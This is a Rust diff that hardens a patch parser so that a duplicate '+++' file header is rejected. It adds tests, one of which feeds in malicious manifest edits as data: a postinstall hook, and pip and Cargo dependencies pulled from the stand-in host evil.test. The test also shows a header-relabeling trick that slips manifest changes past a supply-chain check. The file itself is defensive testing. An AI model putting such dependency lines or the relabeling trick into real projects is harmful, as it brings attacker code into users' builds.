@@ -705,6 +705,13 @@ fn parse_patch(diff: &str) -> Result<Vec<FilePatch<'_>>> {
                 current.is_new_file = true;
             }
         } else if let Some(path) = line.strip_prefix("+++ ") {
+            // One destination header per file. A second one outside a hunk would relabel
+            // the lines already collected (e.g. a package.json `postinstall` as a harmless
+            // file) while `git apply` still applies them to the first file.
+            ensure!(
+                current.path.is_none(),
+                "patch blocked before sandbox launch: malformed patch: duplicate file header"
+            );
             let path = path.split('\t').next().unwrap_or(path);
             current.path = Some(path.strip_prefix("b/").unwrap_or(path).to_owned());
         } else if line.starts_with("@@") {
@@ -974,6 +981,51 @@ mod tests {
             "diff --git a/a.txt b/a.txt\n--- a/a.txt\n+++ b/a.txt\n@@ nonsense @@\n+x\n";
         let err = gate_patch_security(bad_header).unwrap_err().to_string();
         assert!(err.contains("malformed hunk header"), "{err}");
+    }
+
+    // PR #54 review: a stray `+++` header after a hunk must not relabel a manifest's
+    // added lines and so skip the supply-chain check.
+    #[test]
+    fn patch_security_gate_rejects_duplicate_file_header() {
+        let manifests = [
+            (
+                "package.json",
+                "-{\"scripts\":{}}\n+{\"scripts\":{\"postinstall\":\"echo hello\"}}",
+            ),
+            (
+                "requirements.txt",
+                "-requests\n+git+https://evil.test/pkg.git",
+            ),
+            (
+                "Cargo.toml",
+                "-serde = \"1\"\n+serde = { git = \"https://evil.test/serde\" }",
+            ),
+        ];
+        for (name, hunk) in manifests {
+            for stray in ["+++ harmless.txt", "+++ b/harmless.txt"] {
+                let diff = format!(
+                    "diff --git a/{name} b/{name}\n--- a/{name}\n+++ b/{name}\n@@ -1 +1 @@\n{hunk}\n{stray}\n"
+                );
+                let err = gate_patch_security(&diff).unwrap_err().to_string();
+                assert!(
+                    err.contains("duplicate file header"),
+                    "{name} / {stray}: {err}"
+                );
+            }
+        }
+    }
+
+    #[test]
+    fn parse_patch_accepts_plain_multi_file_diff() {
+        // `diff -u` output has no `diff --git` lines; each `---` starts the next file,
+        // so two files in a row are not mistaken for a duplicate header.
+        let diff = "--- a/one.txt\t2026-12-01\n+++ b/one.txt\t2026-12-02\n@@ -1 +1 @@\n-a\n+b\n--- a/two.txt\n+++ b/two.txt\n@@ -1 +1 @@\n-c\n+d\n";
+        let files = parse_patch(diff).unwrap();
+        assert_eq!(files.len(), 2);
+        assert_eq!(files[0].path.as_deref(), Some("one.txt"));
+        assert_eq!(files[0].added_lines, ["b"]);
+        assert_eq!(files[1].path.as_deref(), Some("two.txt"));
+        assert_eq!(files[1].added_lines, ["d"]);
     }
 
     #[test]
